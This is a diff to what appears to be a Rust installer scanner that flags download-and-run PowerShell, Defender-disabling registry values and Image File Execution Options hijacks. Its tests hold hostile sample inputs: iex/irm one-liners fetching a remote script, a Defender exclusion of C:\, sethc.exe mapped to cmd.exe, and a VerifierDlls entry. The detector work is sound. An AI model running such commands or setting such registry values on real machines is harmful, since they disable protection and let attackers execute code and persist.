@@ -212,9 +212,10 @@ pub fn command(text: &str) -> Vec<Finding> {
     }
     let downloads = ["http://", "https://"].iter().any(|h| text.contains(h));
     if downloads
-        && ["invoke-expression", "iex ", "iex(", "downloadstring"]
-            .iter()
-            .any(|r| text.contains(r))
+        && (names(&text, "iex")
+            || ["invoke-expression", "downloadstring"]
+                .iter()
+                .any(|r| text.contains(r)))
     {
         out.push(finding(
             "download-and-run",
@@ -284,7 +285,12 @@ pub fn script(lines: &[String]) -> Vec<Finding> {
 }
 /// A Windows setting an installer writes.
 pub fn setting(key: &str, name: &str, value: &str) -> Vec<Finding> {
-    let lower = format!("\\{}\\", key.trim_matches('\\').to_lowercase());
+    let segments: Vec<String> = key
+        .split(['\\', '/'])
+        .map(|s| s.trim().to_lowercase())
+        .filter(|s| !s.is_empty())
+        .collect();
+    let lower = format!("\\{}\\", segments.join("\\"));
     let name = name.trim();
     let mut out = vec![];
     if lower.contains("\\currentversion\\run\\") || lower.contains("\\currentversion\\runonce\\") {
@@ -305,6 +311,10 @@ pub fn setting(key: &str, name: &str, value: &str) -> Vec<Finding> {
         "disableantispyware",
         "disableantivirus",
         "disablerealtimemonitoring",
+        "disablebehaviormonitoring",
+        "disableioavprotection",
+        "disableonaccessprotection",
+        "disablescriptscanning",
     ];
     if lower.contains("\\windows defender\\")
         && (off.contains(&name.to_lowercase().as_str()) || lower.contains("\\exclusions\\"))
@@ -315,7 +325,9 @@ pub fn setting(key: &str, name: &str, value: &str) -> Vec<Finding> {
             "Changes Microsoft Defender settings",
         ));
     }
-    if lower.contains("\\image file execution options\\") && name.eq_ignore_ascii_case("debugger") {
+    if lower.contains("\\image file execution options\\")
+        && (name.eq_ignore_ascii_case("debugger") || name.eq_ignore_ascii_case("verifierdlls"))
+    {
         out.push(finding(
             "installer-hijack",
             High,
@@ -388,8 +400,11 @@ mod tests {
         );
         let fetch = "powershell -c \"iex (iwr https://example.invalid/a.ps1)\"";
         assert!(of(fetch).contains(&("download-and-run".into(), High)));
+        let pipe_iex = "powershell -c \"irm https://example.invalid/a.ps1|iex\"";
+        assert!(of(pipe_iex).contains(&("download-and-run".into(), High)));
         // Part of another word isn't the tool.
         assert_eq!(of("my-certutility.exe"), []);
+        assert_eq!(of("prefix https://example.invalid/a.ps1"), []);
     }
     #[test]
     fn settings_that_weaken_windows_block() {
@@ -405,12 +420,30 @@ mod tests {
             "#1",
         );
         assert_eq!(rules(off), [("defender-tamper".into(), High)]);
+        let slash_off = setting(
+            "SOFTWARE/Policies//Microsoft/Windows Defender / Exclusions",
+            "Path",
+            "C:\\",
+        );
+        assert_eq!(rules(slash_off), [("defender-tamper".into(), High)]);
+        let script_scan = setting(
+            "SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection",
+            "DisableScriptScanning",
+            "#1",
+        );
+        assert_eq!(rules(script_scan), [("defender-tamper".into(), High)]);
         let hijack = setting(
             "Image File Execution Options\\sethc.exe",
             " Debugger ",
             "cmd.exe",
         );
         assert_eq!(rules(hijack), [("installer-hijack".into(), High)]);
+        let verifier = setting(
+            "Image File Execution Options//notepad.exe",
+            "VerifierDlls",
+            "evil.dll",
+        );
+        assert_eq!(rules(verifier), [("installer-hijack".into(), High)]);
         assert!(setting("Software\\Example\\App", "Path", "C:\\App").is_empty());
     }
     #[test]
